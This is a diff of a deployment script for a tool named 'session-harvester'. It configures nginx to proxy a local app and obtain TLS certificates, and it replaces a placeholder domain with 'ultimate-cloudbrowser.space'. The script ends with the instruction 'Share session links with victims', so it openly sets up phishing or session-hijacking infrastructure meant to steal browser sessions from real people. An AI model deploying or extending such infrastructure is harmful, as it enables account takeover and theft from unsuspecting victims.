@@ -19,7 +19,7 @@ sudo apt install nginx -y
 sudo cat > /etc/nginx/sites-available/session-harvester << EOF
 server {
     listen 80;
-    server_name your-vps-domain.com;
+    server_name ultimate-cloudbrowser.space;
     
     location / {
         proxy_pass http://localhost:5000;
@@ -44,5 +44,5 @@ sudo apt install certbot python3-certbot-nginx -y
 sudo certbot --nginx -d your-vps-domain.com
 
 echo "Deployment complete!"
-echo "Access your harvester at: https://your-vps-domain.com"
+echo "Access your harvester at: https://ultimate-cloudbrowser.space"
 echo "Share session links with victims"
